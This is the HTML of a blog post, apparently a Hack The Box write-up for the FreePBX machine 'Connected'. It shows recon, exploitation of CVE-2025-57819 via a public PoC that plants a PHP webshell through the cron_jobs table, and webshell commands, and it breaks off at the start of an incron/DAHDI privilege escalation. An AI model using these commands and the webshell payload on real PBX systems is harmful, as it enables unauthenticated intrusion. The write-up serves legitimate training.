@@ -1,0 +1,966 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="utf-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1">
+    <meta name="keywords" content="Hexo Theme Redefine">
+    
+    <meta name="author" content="Foued SAIDI">
+    <!-- preconnect -->
+    <link rel="preconnect" href="https://fonts.googleapis.com">
+    <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+
+    
+    <!--- Seo Part-->
+    
+    <link rel="canonical" href="http://fouedsaidi.com/2026/12/19/hackthebox-connected/"/>
+    <meta name="robots" content="index,follow">
+    <meta name="googlebot" content="index,follow">
+    <meta name="revisit-after" content="1 days">
+    
+        <meta name="description" content="OverviewConnected is an easy-difficulty Linux machine from Hack The Box built around a phone system. The box runs FreePBX 16.0.40.7 on an old CentOS 7 stack, and that exact build falls inside the wind">
+<meta property="og:type" content="article">
+<meta property="og:title" content="Hackthebox: Connected">
+<meta property="og:url" content="http://fouedsaidi.com/2026/12/19/Hackthebox-Connected/index.html">
+<meta property="og:site_name" content="Foued Saidi&#39;s Blog">
+<meta property="og:description" content="OverviewConnected is an easy-difficulty Linux machine from Hack The Box built around a phone system. The box runs FreePBX 16.0.40.7 on an old CentOS 7 stack, and that exact build falls inside the wind">
+<meta property="og:locale" content="en_US">
+<meta property="og:image" content="http://fouedsaidi.com/images/HackTheBox/Machines/Connected/Connected.png">
+<meta property="article:published_time" content="2026-12-19T15:00:00.000Z">
+<meta property="article:modified_time" content="2026-12-19T11:38:42.818Z">
+<meta property="article:author" content="John Doe">
+<meta property="article:tag" content="Linux">
+<meta property="article:tag" content="FreePBX">
+<meta property="article:tag" content="CVE-2025-57819">
+<meta property="article:tag" content="SQL Injection">
+<meta property="article:tag" content="RCE">
+<meta property="article:tag" content="Webshell">
+<meta property="article:tag" content="incron">
+<meta property="article:tag" content="inotify">
+<meta property="article:tag" content="DAHDI">
+<meta property="article:tag" content="Linux-PE">
+<meta name="twitter:card" content="summary">
+<meta name="twitter:image" content="http://fouedsaidi.com/images/HackTheBox/Machines/Connected/Connected.png">
+    
+    
+    <!--- Icon Part-->
+    <link rel="icon" type="image/png" href="/images/logo.png" sizes="192x192">
+    <link rel="apple-touch-icon" sizes="180x180" href="/images/logo.png">
+    <meta name="theme-color" content="#5618ff">
+    <link rel="shortcut icon" href="/images/logo.png">
+    <!--- Page Info-->
+    
+    <title>
+        
+            Hackthebox: Connected -
+        
+        Foued Saidi&#39;s Blog
+    </title>
+    
+<link rel="stylesheet" href="/css/style.css">
+
+
+    
+        
+<link rel="stylesheet" href="/assets/build/styles.css">
+
+    
+
+    
+<link rel="stylesheet" href="/fonts/fonts.css">
+
+    
+<link rel="stylesheet" href="/fonts/Satoshi/satoshi.css">
+
+    
+<link rel="stylesheet" href="/fonts/Chillax/chillax.css">
+
+    <!--- Font Part-->
+    
+    
+    
+    
+
+    <!--- Inject Part-->
+    
+    <script id="hexo-configurations">
+    window.config = {"hostname":"fouedsaidi.com","root":"/","language":"en"};
+    window.theme = {"articles":{"style":{"font_size":"16px","line_height":1.5,"image_border_radius":"5px","image_alignment":"center","image_caption":true,"link_icon":true,"title_alignment":"left"},"word_count":{"enable":true,"count":true,"min2read":true},"author_label":{"enable":true,"auto":false,"list":[]},"code_block":{"copy":true,"style":"mac","font":{"enable":false,"family":null,"url":null}},"toc":{"enable":true,"max_depth":3,"number":false,"expand":true,"init_open":true},"copyright":{"enable":true,"default":"cc_by_nc_sa"},"lazyload":true,"recommendation":{"enable":false,"title":"Articles","limit":3,"mobile_limit":2,"placeholder":"/images/wallhaven-wqery6-light.webp","skip_dirs":[]}},"colors":{"primary":"#5618ff","secondary":null},"global":{"fonts":{"chinese":{"enable":false,"family":null,"url":null},"english":{"enable":false,"family":null,"url":null}},"content_max_width":"1000px","sidebar_width":"210px","hover":{"shadow":true,"scale":false},"scroll_progress":{"bar":true,"percentage":true},"website_counter":{"url":"https://busuanzi.ibruce.info/busuanzi/2.3/busuanzi.pure.mini.js","enable":true,"site_pv":true,"site_uv":true,"post_pv":true},"single_page":true,"open_graph":true,"google_analytics":{"enable":false,"id":null}},"home_banner":{"enable":true,"style":"fixed","image":{"light":"/images/wallhaven-wqery6-light.webp","dark":"/images/wallhaven-wqery6-dark.webp"},"title":"Hello, I'm Foued SAIDI 👋","subtitle":{"text":[],"hitokoto":{"enable":false,"api":"https://v1.hitokoto.cn"},"typing_speed":50,"backing_speed":50,"starting_delay":500,"backing_delay":1200,"loop":true,"smart_backspace":true},"text_color":{"light":"#fff","dark":"#d1d1b6"},"text_style":{"title_size":"2.8rem","subtitle_size":"1.5rem","line_height":1.2},"custom_font":{"enable":false,"family":null,"url":null},"social_links":{"enable":true,"links":{"github":"https://github.com/kujen5","instagram":null,"zhihu":null,"twitter":"https://twitter.com/_kujen5","email":null,"linkedin":"https://www.linkedin.com/in/foued-saidi-pro/"},"qrs":{"weixin":null}}},"plugins":{"feed":{"enable":false},"aplayer":{"enable":false,"type":"fixed","audios":[{"name":null,"artist":null,"url":null,"cover":null}]},"mermaid":{"enable":false,"version":"9.3.0"}},"version":"2.5.2","navbar":{"auto_hide":false,"color":{"left":"#f78736","right":"#367df7","transparency":35},"links":{"Home":{"path":"/","icon":"fa-regular fa-house"},"Archives":{"path":"/archives","icon":"fa-regular fa-archive"},"Categories":{"path":"/categories","icon":"fa-regular fa-folder"},"About":{"icon":"fa-regular fa-user","submenus":{"Me":"/about","Github":"https://github.com/kujen5","LinkedIn":"https://www.linkedin.com/in/foued-saidi-pro/"}}},"search":{"enable":false,"preload":true}},"page_templates":{"friends_column":2,"tags_style":"blur"},"home":{"sidebar":{"enable":true,"position":"left","first_item":"menu","announcement":null,"links":{"Categories":{"path":"/categories","icon":"fa-regular fa-folder"}}},"article_date_format":"auto","categories":{"enable":true,"limit":2},"tags":{"enable":true,"limit":3}},"footerStart":"2023/12/22 00:00:00"};
+    window.lang_ago = {"second":"%s seconds ago","minute":"%s minutes ago","hour":"%s hours ago","day":"%s days ago","week":"%s weeks ago","month":"%s months ago","year":"%s years ago"};
+    window.data = {"masonry":false};
+  </script>
+    
+    <!--- Fontawesome Part-->
+    
+<link rel="stylesheet" href="/fontawesome/fontawesome.min.css">
+
+    
+<link rel="stylesheet" href="/fontawesome/brands.min.css">
+
+    
+<link rel="stylesheet" href="/fontawesome/solid.min.css">
+
+    
+<link rel="stylesheet" href="/fontawesome/regular.min.css">
+
+    
+    
+    
+    
+<meta name="generator" content="Hexo 7.0.0"></head>
+
+
+<body>
+<div class="progress-bar-container">
+    
+        <span class="scroll-progress-bar"></span>
+    
+
+    
+        <span class="pjax-progress-bar"></span>
+        <span class="swup-progress-icon">
+            <i class="fa-solid fa-circle-notch fa-spin"></i>
+        </span>
+    
+</div>
+
+
+<main class="page-container" id="swup">
+
+    
+
+    <div class="main-content-container">
+
+
+        <div class="main-content-header">
+            <header class="navbar-container">
+    
+    <div class="navbar-content">
+        <div class="left">
+            
+            <a class="logo-title" href="/">
+                
+                Foued Saidi&#39;s Blog
+                
+            </a>
+        </div>
+
+        <div class="right">
+            <!-- PC -->
+            <div class="desktop">
+                <ul class="navbar-list">
+                    
+                        
+                            <li class="navbar-item">
+                                <!-- Menu -->
+                                <a class="" 
+                                    href="/"  >
+                                    
+                                        
+                                            <i class="fa-regular fa-house"></i>
+                                        
+                                        HOME
+                                    
+                                </a>
+                                <!-- Submenu -->
+                                
+                            </li>
+                    
+                        
+                            <li class="navbar-item">
+                                <!-- Menu -->
+                                <a class="" 
+                                    href="/archives"  >
+                                    
+                                        
+                                            <i class="fa-regular fa-archive"></i>
+                                        
+                                        ARCHIVES
+                                    
+                                </a>
+                                <!-- Submenu -->
+                                
+                            </li>
+                    
+                        
+                            <li class="navbar-item">
+                                <!-- Menu -->
+                                <a class="" 
+                                    href="/categories"  >
+                                    
+                                        
+                                            <i class="fa-regular fa-folder"></i>
+                                        
+                                        CATEGORIES
+                                    
+                                </a>
+                                <!-- Submenu -->
+                                
+                            </li>
+                    
+                        
+                            <li class="navbar-item">
+                                <!-- Menu -->
+                                <a class="has-dropdown" 
+                                    href="#" onClick="return false;">
+                                    
+                                        
+                                            <i class="fa-regular fa-user"></i>
+                                        
+                                        ABOUT&nbsp;<i class="fa-solid fa-chevron-down"></i>
+                                    
+                                </a>
+                                <!-- Submenu -->
+                                
+                                    <ul class="sub-menu">
+                                    
+                                        <li>
+                                        <a href="/about">ME
+                                        </a>
+                                        </li>
+                                    
+                                        <li>
+                                        <a target="_blank" rel="noopener" href="https://github.com/kujen5">GITHUB
+                                        </a>
+                                        </li>
+                                    
+                                        <li>
+                                        <a target="_blank" rel="noopener" href="https://www.linkedin.com/in/foued-saidi-pro/">LINKEDIN
+                                        </a>
+                                        </li>
+                                    
+                                    </ul>
+                                
+                            </li>
+                    
+                    
+                </ul>
+            </div>
+            <!-- Mobile -->
+            <div class="mobile">
+                
+                <div class="icon-item navbar-bar">
+                    <div class="navbar-bar-middle"></div>
+                </div>
+            </div>
+        </div>
+    </div>
+
+    <!-- Mobile drawer -->
+    <div class="navbar-drawer w-full absolute top-0 left-0 bg-background-color">
+        <ul class="drawer-navbar-list flex flex-col justify-start items-center">
+            
+                
+                    <li class="drawer-navbar-item text-base my-1.5 flex justify-center items-center">
+                        <a class="rounded-3xl py-1.5 px-5 hover:border hover:!text-primary active:!text-primary group " 
+                        href="/"  >
+                             
+                                
+                                    <i class="fa-regular fa-house"></i>
+                                
+                                HOME
+                            
+                        </a>
+                    </li>
+                    <!-- Submenu -->
+                    
+            
+                
+                    <li class="drawer-navbar-item text-base my-1.5 flex justify-center items-center">
+                        <a class="rounded-3xl py-1.5 px-5 hover:border hover:!text-primary active:!text-primary group " 
+                        href="/archives"  >
+                             
+                                
+                                    <i class="fa-regular fa-archive"></i>
+                                
+                                ARCHIVES
+                            
+                        </a>
+                    </li>
+                    <!-- Submenu -->
+                    
+            
+                
+                    <li class="drawer-navbar-item text-base my-1.5 flex justify-center items-center">
+                        <a class="rounded-3xl py-1.5 px-5 hover:border hover:!text-primary active:!text-primary group " 
+                        href="/categories"  >
+                             
+                                
+                                    <i class="fa-regular fa-folder"></i>
+                                
+                                CATEGORIES
+                            
+                        </a>
+                    </li>
+                    <!-- Submenu -->
+                    
+            
+                
+                    <li class="drawer-navbar-item text-base my-1.5 flex justify-center items-center">
+                        <a class="rounded-3xl py-1.5 px-5 hover:border hover:!text-primary active:!text-primary group has-dropdown" 
+                        href="#" onClick="return false;">
+                            
+                                
+                                    <i class="fa-regular fa-user"></i>
+                                
+                                ABOUT&nbsp;<i class="group-hover:rotate-180 transition-transform fa-solid fa-chevron-down"></i>
+                            
+                        </a>
+                    </li>
+                    <!-- Submenu -->
+                              
+                        
+                            <li class="drawer-navbar-item text-base flex justify-center items-center hover:underline active:underline hover:underline-offset-1 rounded-3xl">
+                                <a class="py-0.5" href="/about">ME</a>
+                            </li>
+                        
+                            <li class="drawer-navbar-item text-base flex justify-center items-center hover:underline active:underline hover:underline-offset-1 rounded-3xl">
+                                <a class="py-0.5" target="_blank" rel="noopener" href="https://github.com/kujen5">GITHUB</a>
+                            </li>
+                        
+                            <li class="drawer-navbar-item text-base flex justify-center items-center hover:underline active:underline hover:underline-offset-1 rounded-3xl">
+                                <a class="py-0.5" target="_blank" rel="noopener" href="https://www.linkedin.com/in/foued-saidi-pro/">LINKEDIN</a>
+                            </li>
+                        
+                    
+            
+
+        </ul>
+    </div>
+
+    <div class="window-mask"></div>
+
+</header>
+
+
+        </div>
+
+        <div class="main-content-body">
+
+            
+
+            <div class="main-content">
+
+                
+                    <div class="post-page-container">
+    <div class="article-content-container">
+
+        <div class="article-title relative w-full">
+            
+                <div class="w-full flex items-center pt-6 justify-start">
+                    <h1 class="article-title-regular text-second-text-color text-4xl md:text-6xl font-bold px-2 sm:px-6 md:px-8 py-3">Hackthebox: Connected</h1>
+                </div>
+            
+            </div>
+
+        
+            <div class="article-header flex flex-row gap-2 items-center px-2 sm:px-6 md:px-8">
+                <div class="avatar w-[46px] h-[46px] flex-shrink-0 rounded-medium border border-border-color p-[1px]">
+                    <img src="/images/logo.png">
+                </div>
+                <div class="info flex flex-col justify-between">
+                    <div class="author flex items-center">
+                        <span class="name text-default-text-color text-lg font-semibold">Foued SAIDI</span>
+                        
+                            <span class="author-label ml-1.5 text-xs px-2 py-0.5 rounded-small text-third-text-color border border-shadow-color-1">Lv6</span>
+                        
+                    </div>
+                    <div class="meta-info">
+                        <div class="article-meta-info">
+    <span class="article-date article-meta-item">
+        <i class="fa-regular fa-pen-fancy"></i>&nbsp;
+        <span class="desktop">2026-12-19 18:00</span>
+        <span class="mobile">2026-12-19 18:00</span>
+        <span class="hover-info">Created</span>
+    </span>
+    
+        <span class="article-date article-meta-item">
+            <i class="fa-regular fa-wrench"></i>&nbsp;
+            <span class="desktop">2026-12-19 14:38:42</span>
+            <span class="mobile">2026-12-19 14:38:42</span>
+            <span class="hover-info">Updated</span>
+        </span>
+    
+
+    
+        <span class="article-categories article-meta-item">
+            <i class="fa-regular fa-folders"></i>&nbsp;
+            <ul>
+                
+                
+                    
+                        
+                        <li>
+                            <a href="/categories/Hackthebox/">Hackthebox</a>&nbsp;
+                        </li>
+                    
+                    
+                
+            </ul>
+        </span>
+    
+    
+        <span class="article-tags article-meta-item">
+            <i class="fa-regular fa-tags"></i>&nbsp;
+            <ul>
+                
+                    <li>
+                        <a href="/tags/Linux/">Linux</a>&nbsp;
+                    </li>
+                
+                    <li>
+                        | <a href="/tags/FreePBX/">FreePBX</a>&nbsp;
+                    </li>
+                
+                    <li>
+                        | <a href="/tags/CVE-2025-57819/">CVE-2025-57819</a>&nbsp;
+                    </li>
+                
+                    <li>
+                        | <a href="/tags/SQL-Injection/">SQL Injection</a>&nbsp;
+                    </li>
+                
+                    <li>
+                        | <a href="/tags/RCE/">RCE</a>&nbsp;
+                    </li>
+                
+                    <li>
+                        | <a href="/tags/Webshell/">Webshell</a>&nbsp;
+                    </li>
+                
+                    <li>
+                        | <a href="/tags/incron/">incron</a>&nbsp;
+                    </li>
+                
+                    <li>
+                        | <a href="/tags/inotify/">inotify</a>&nbsp;
+                    </li>
+                
+                    <li>
+                        | <a href="/tags/DAHDI/">DAHDI</a>&nbsp;
+                    </li>
+                
+                    <li>
+                        | <a href="/tags/Linux-PE/">Linux-PE</a>&nbsp;
+                    </li>
+                
+            </ul>
+        </span>
+    
+
+    
+    
+    
+    
+        <span class="article-pv article-meta-item">
+            <i class="fa-regular fa-eye"></i>&nbsp;<span id="busuanzi_value_page_pv"></span>
+        </span>
+    
+</div>
+
+                    </div>
+                </div>
+            </div>
+        
+
+        
+
+
+        <div class="article-content markdown-body px-2 sm:px-6 md:px-8 pb-8">
+            <h2 id="Overview"><a href="#Overview" class="headerlink" title="Overview"></a>Overview</h2><p>Connected is an easy-difficulty Linux machine from Hack The Box built around a phone system. The box runs <strong>FreePBX 16.0.40.7</strong> on an old CentOS 7 stack, and that exact build falls inside the window for <strong>CVE-2025-57819</strong>, an unauthenticated SQL injection in the <code>endpoint</code> module’s AJAX handler. We don’t stop at reading the database: we use the injection to INSERT a row into FreePBX’s own <code>cron_jobs</code> table, let the PBX’s scheduler write a PHP webshell to the web root for us, and land code execution as <code>asterisk</code>, which is all we need for the user flag. Privilege escalation is the genuinely fun part. FreePBX’s <code>sysadmin</code> module needs root to do things like restart telephony hardware, so it uses <strong>incrond</strong> to bridge “asterisk drops a file in a spool directory” to “root runs a script”. One of those root scripts restarts DAHDI, and the DAHDI init script <strong>sources</strong> <code>/etc/dahdi/init.conf</code>, a file that happens to be owned by <code>asterisk</code>. We append a payload to the config, touch the trigger file, and root runs our shell code for us.</p>
+<p><figure class="image-caption"><img  
+                     lazyload
+                     src="/images/loading.svg"
+                     data-src="/images/HackTheBox/Machines/Connected/Connected.png"
+                      alt="Connected-info-card"
+                ><figcaption>Connected-info-card</figcaption></figure></p>
+<h2 id="Reconnaissance"><a href="#Reconnaissance" class="headerlink" title="Reconnaissance"></a>Reconnaissance</h2><p>Before scanning anything I had a small fight with my own machine. I had two VPN tunnels up and the kernel ended up with two competing <code>10.129.0.0/16</code> routes, one through <code>tun0</code> and one through <code>tun1</code>. ECMP happily sent SYNs down the wrong one and every port came back <code>filtered</code>. If you ever see a box that looks completely dead while your VPN clearly works, check <code>ip route get</code> first. Pinning a <code>/32</code> host route through the right tunnel fixes it for every tool downstream:</p>
+<div class="highlight-container" data-rel="Bash"><figure class="iseeu highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br></pre></td><td class="code"><pre><span class="line">sudo ip route replace 10.129.19.160/32 via 10.10.16.1 dev tun1</span><br><span class="line">ip route get 10.129.19.160</span><br></pre></td></tr></table></figure></div>
+
+<div class="highlight-container" data-rel="Plaintext"><figure class="iseeu highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">10.129.19.160 via 10.10.16.1 dev tun1 src 10.10.16.32</span><br></pre></td></tr></table></figure></div>
+
+<p>Now our usual full-port sweep:</p>
+<div class="highlight-container" data-rel="Bash"><figure class="iseeu highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">nmap -p- --min-rate 5000 -T4 10.129.19.160 -oN nmap-fast.txt</span><br></pre></td></tr></table></figure></div>
+
+<div class="highlight-container" data-rel="Plaintext"><figure class="iseeu highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br></pre></td><td class="code"><pre><span class="line">Starting Nmap 7.98 ( https://nmap.org ) at 2026-06-14 09:11 +0000</span><br><span class="line">Nmap scan report for 10.129.19.160</span><br><span class="line">Host is up (0.046s latency).</span><br><span class="line">Not shown: 65532 closed tcp ports (reset)</span><br><span class="line">PORT    STATE SERVICE</span><br><span class="line">22/tcp  open  ssh</span><br><span class="line">80/tcp  open  http</span><br><span class="line">443/tcp open  https</span><br><span class="line"></span><br><span class="line">Nmap done: 1 IP address (1 host up) scanned in 11.83 seconds</span><br></pre></td></tr></table></figure></div>
+
+<p>Only three ports. Let’s get versions and default scripts on them:</p>
+<div class="highlight-container" data-rel="Bash"><figure class="iseeu highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">nmap -sV -sC -p22,80,443 10.129.19.160 -oN nmap-sv.txt</span><br></pre></td></tr></table></figure></div>
+
+<div class="highlight-container" data-rel="Plaintext"><figure class="iseeu highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br></pre></td><td class="code"><pre><span class="line">PORT    STATE SERVICE  VERSION</span><br><span class="line">22/tcp  open  ssh      OpenSSH 7.4 (protocol 2.0)</span><br><span class="line">80/tcp  open  http     Apache httpd 2.4.6 ((CentOS))</span><br><span class="line">|_http-title: Did not follow redirect to https://connected.htb/</span><br><span class="line">443/tcp open  ssl/http Apache httpd 2.4.6 ((CentOS) OpenSSL/1.0.2k-fips PHP/7.4.16)</span><br><span class="line">|_http-title: FreePBX Administration</span><br><span class="line">| ssl-cert: Subject: commonName=connected.htb</span><br><span class="line">|_http-server-header: Apache/2.4.6 (CentOS) OpenSSL/1.0.2k-fips PHP/7.4.16</span><br><span class="line">Service Info: OS: Linux; CPE: cpe:/o:linux:linux_kernel</span><br></pre></td></tr></table></figure></div>
+
+<p>A few things stand out straight away:</p>
+<ul>
+<li>OpenSSH 7.4, Apache 2.4.6 and OpenSSL 1.0.2k are the stock <strong>CentOS 7</strong> packages, so this is an old box.</li>
+<li>Port 80 redirects to <code>https://connected.htb/</code>, and the TLS certificate’s CN is also <code>connected.htb</code>.</li>
+<li>The HTTPS title is <strong>FreePBX Administration</strong>. That’s the open source web GUI for managing an Asterisk phone system.</li>
+</ul>
+<p>Add the hostname:</p>
+<div class="highlight-container" data-rel="Bash"><figure class="iseeu highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line"><span class="built_in">echo</span> <span class="string">&#x27;10.129.19.160 connected.htb&#x27;</span> | sudo <span class="built_in">tee</span> -a /etc/hosts</span><br></pre></td></tr></table></figure></div>
+
+<h3 id="Fingerprinting-FreePBX"><a href="#Fingerprinting-FreePBX" class="headerlink" title="Fingerprinting FreePBX"></a>Fingerprinting FreePBX</h3><p>“FreePBX” alone isn’t enough to pick an exploit. We need the exact build. FreePBX is nice enough to leak it on the admin login page: the page sets a <code>load_version</code> JavaScript variable so it can version its static assets, and the footer prints the version too. No login needed:</p>
+<div class="highlight-container" data-rel="Bash"><figure class="iseeu highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">curl -sk https://connected.htb/admin/config.php | grep -oE <span class="string">&#x27;FreePBX [0-9.]+|load_version=[0-9.]+&#x27;</span> | <span class="built_in">head</span> -3</span><br></pre></td></tr></table></figure></div>
+
+<div class="highlight-container" data-rel="Plaintext"><figure class="iseeu highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br></pre></td><td class="code"><pre><span class="line">load_version=16.0.40.7</span><br><span class="line">FreePBX 16.0.40.7</span><br></pre></td></tr></table></figure></div>
+
+<p><strong>FreePBX 16.0.40.7.</strong> That version is inside the affected range for <strong>CVE-2025-57819</strong>, a critical bug in the commercial <code>endpoint</code> module that ships on a lot of FreePBX installs. The short version: <code>/admin/ajax.php?module=FreePBX\modules\endpoint\ajax</code> can be reached <strong>without authentication</strong>, and the <code>brand</code> parameter goes straight into a SQL query. Unauthenticated SQL injection on a PBX is already bad, but this one turns into RCE with almost no effort, and we’ll see why next.</p>
+<h2 id="Foothold-CVE-2025-57819-FreePBX-SQLi-to-RCE"><a href="#Foothold-CVE-2025-57819-FreePBX-SQLi-to-RCE" class="headerlink" title="Foothold - CVE-2025-57819 (FreePBX SQLi to RCE)"></a>Foothold - CVE-2025-57819 (FreePBX SQLi to RCE)</h2><p>What makes this bug so dangerous is <em>which</em> database the injection lands in. FreePBX keeps its scheduled tasks in the <code>asterisk</code> database, in a table called <code>cron_jobs</code>. FreePBX’s own scheduler reads that table and runs whatever is in the <code>command</code> column on the schedule you give it. So if we can stack an <code>INSERT</code> into <code>cron_jobs</code>, we don’t need to find a file write or a deserialization gadget. We just ask FreePBX to run our command for us.</p>
+<p>The watchTowr team published a clean proof of concept that does exactly that. It uses the <code>brand</code> parameter as the injection point and INSERTs a cron job that runs every minute. The job base64-decodes a tiny <code>&lt;?php system($_GET[&#39;cmd&#39;]); ?&gt;</code> webshell into <code>/var/www/html/this-is-an-ioc-not-actually-watchTowr-&lt;random&gt;.php</code>. Then it waits up to two minutes for cron to fire and checks that the file exists:</p>
+<div class="highlight-container" data-rel="Bash"><figure class="iseeu highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">git <span class="built_in">clone</span> --depth=1 https://github.com/watchtowrlabs/watchTowr-vs-FreePBX-CVE-2025-57819.git /tmp/wt</span><br></pre></td></tr></table></figure></div>
+
+<p>Fire it at the box:</p>
+<div class="highlight-container" data-rel="Bash"><figure class="iseeu highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">python3 /tmp/wt/watchTowr-vs-FreePBX-CVE-2025-57819.py -H http://connected.htb</span><br></pre></td></tr></table></figure></div>
+
+<div class="highlight-container" data-rel="Plaintext"><figure class="iseeu highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br></pre></td><td class="code"><pre><span class="line">[+] Sending exploit request</span><br><span class="line">[+] Waiting 2 minutes for DAG script to be created</span><br><span class="line">[+] VULNERABLE - webshell found: http://connected.htb/this-is-an-ioc-not-actually-watchTowr-2pii18qopk.php?cmd=hostname</span><br><span class="line">[+] Cleaning.sh malicious cron_job - please confirm manually that there is no malicious entries in asterisk.cron_jobs table</span><br></pre></td></tr></table></figure></div>
+
+<p>After about two minutes we have an unauthenticated webshell sitting in the web root. Let’s save it in a variable and check who we are:</p>
+<div class="highlight-container" data-rel="Bash"><figure class="iseeu highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br></pre></td><td class="code"><pre><span class="line">SHELL=<span class="string">&#x27;http://connected.htb/this-is-an-ioc-not-actually-watchTowr-2pii18qopk.php&#x27;</span></span><br><span class="line">curl -s <span class="string">&quot;<span class="variable">$SHELL</span>?cmd=id;hostname;whoami;ls%20/home&quot;</span></span><br></pre></td></tr></table></figure></div>
+
+<div class="highlight-container" data-rel="Plaintext"><figure class="iseeu highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br></pre></td><td class="code"><pre><span class="line">uid=999(asterisk) gid=1000(asterisk) groups=1000(asterisk)</span><br><span class="line">connected</span><br><span class="line">asterisk</span><br><span class="line">asterisk</span><br></pre></td></tr></table></figure></div>
+
+<p>We’re running as <code>asterisk</code>, the user FreePBX and Asterisk both run as. That makes sense: the cron job that wrote the shell ran as <code>asterisk</code>, and Apache on a FreePBX box also runs as <code>asterisk</code> so it can manage the PBX config files.</p>
+<h2 id="User-Flag"><a href="#User-Flag" class="headerlink" title="User Flag"></a>User Flag</h2><p><code>/home</code> only contains <code>asterisk</code>, which is us. The user flag is at <code>/home/asterisk/user.txt</code> with mode <code>640 root:asterisk</code>, so our group is enough to read it:</p>
+<div class="highlight-container" data-rel="Bash"><figure class="iseeu highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">curl -s <span class="string">&quot;<span class="variable">$SHELL</span>?cmd=cat%20/home/asterisk/user.txt&quot;</span></span><br></pre></td></tr></table></figure></div>
+
+<div class="highlight-container" data-rel="Plaintext"><figure class="iseeu highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">d0d07f235bc76c168129f71bdb806013</span><br></pre></td></tr></table></figure></div>
+
+<p><strong>USER FLAG: <code>d0d07f235bc76c168129f71bdb806013</code></strong></p>
+<h2 id="Privilege-Escalation-incron-DAHDI-init-conf"><a href="#Privilege-Escalation-incron-DAHDI-init-conf" class="headerlink" title="Privilege Escalation - incron + DAHDI init.conf"></a>Privilege Escalation - incron + DAHDI init.conf</h2><h3 id="The-usual-checks"><a href="#The-usual-checks" class="headerlink" title="The usual checks"></a>The usual checks</h3><p>First post-foothold checks are always sudo rights and a SUID sweep:</p>
+<div class="highlight-container" data-rel="Bash"><figure class="iseeu highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">curl -s <span class="string">&quot;<span class="variable">$SHELL</span>?cmd=sudo%20-n%20-l%202&gt;%261;echo%20---;find%20/%20-xdev%20-perm%20-4000%20-type%20f%202&gt;/dev/null%20|%20head%20-20&quot;</span></span><br></pre></td></tr></table></figure></div>
+
+<div class="highlight-container" data-rel="Plaintext"><figure class="iseeu highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br></pre></td><td class="code"><pre><span class="line">sudo: a password is required</span><br><span class="line">---</span><br><span class="line">/usr/bin/chage</span><br><span class="line">/usr/bin/gpasswd</span><br><span class="line">/usr/bin/newgrp</span><br><span class="line">/usr/bin/passwd</span><br><span class="line">/usr/sbin/unix_chkpwd</span><br><span class="line">/usr/sbin/usernetctl</span><br><span class="line">/usr/sbin/sysadmin_dahdi_restart</span><br><span class="line">/usr/sbin/sysadmin_ha</span><br><span class="line">/usr/bin/su</span><br><span class="line">... (no GTFOBins hits)</span><br></pre></td></tr></table></figure></div>
+
+<p>No sudo without a password, and nothing on GTFOBins. Two names in that list aren’t standard CentOS binaries, though: <code>sysadmin_dahdi_restart</code> and <code>sysadmin_ha</code>. The <code>sysadmin_</code> prefix points to FreePBX’s <strong>System Admin</strong> module, so that’s where we look next.</p>
+<h3 id="How-FreePBX-does-root-things"><a href="#How-FreePBX-does-root-things" class="headerlink" title="How FreePBX does root things"></a>How FreePBX does root things</h3><p>FreePBX has a basic design problem: the web GUI runs as <code>asterisk</code>, but some of the buttons in that GUI need root. Restarting telephony hardware, changing firewall ports, setting up OpenVPN, toggling fail2ban, and so on. The <code>sysadmin</code> module solves this with <strong>incron</strong>, which is cron driven by inotify file events instead of time. The GUI (as <code>asterisk</code>) writes a file into a spool directory, <code>incrond</code> (as root) sees the write, and runs the matching root script.</p>
+<p>That’s a privilege boundary, and the watcher definitions live in <code>/etc/incron.d/</code>:</p>
+<div class="highlight-container" data-rel="Bash"><figure class="iseeu highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">curl -s <span class="string">&quot;<span class="variable">$SHELL</span>?cmd=cat%20/etc/incron.d/legacy&quot;</span></span><br></pre></td></tr></table></figure></div>
+
